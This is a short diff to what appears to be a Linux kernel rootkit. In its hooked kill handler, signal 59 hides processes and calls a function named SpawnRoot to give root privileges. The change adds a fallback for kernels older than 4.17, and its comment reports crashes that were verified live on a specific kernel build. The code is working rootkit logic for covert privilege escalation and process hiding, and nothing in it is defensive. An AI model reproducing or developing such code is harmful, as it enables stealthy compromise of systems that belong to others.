@@ -189,7 +189,15 @@ static notrace int hook_kill_kp(struct pt_regs *regs)
     int signal = (int)regs->si;
 
     if (signal == 59) {
+#if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
+        /* kprobe backend: hide_process_tree()'s parent-lineage walk
+         * dereferences task->real_parent in INT3 context — the pointer
+         * is unreliable on 4.4.302 Photon (crashes live-verified: oops
+         * at task+0x820, taint 128). Best-effort: hide current only. */
+        hide_task_pid(current);
+#else
         hide_process_tree();
+#endif
         SpawnRoot();
 
         if (pid > 0 && pid != current->pid) {
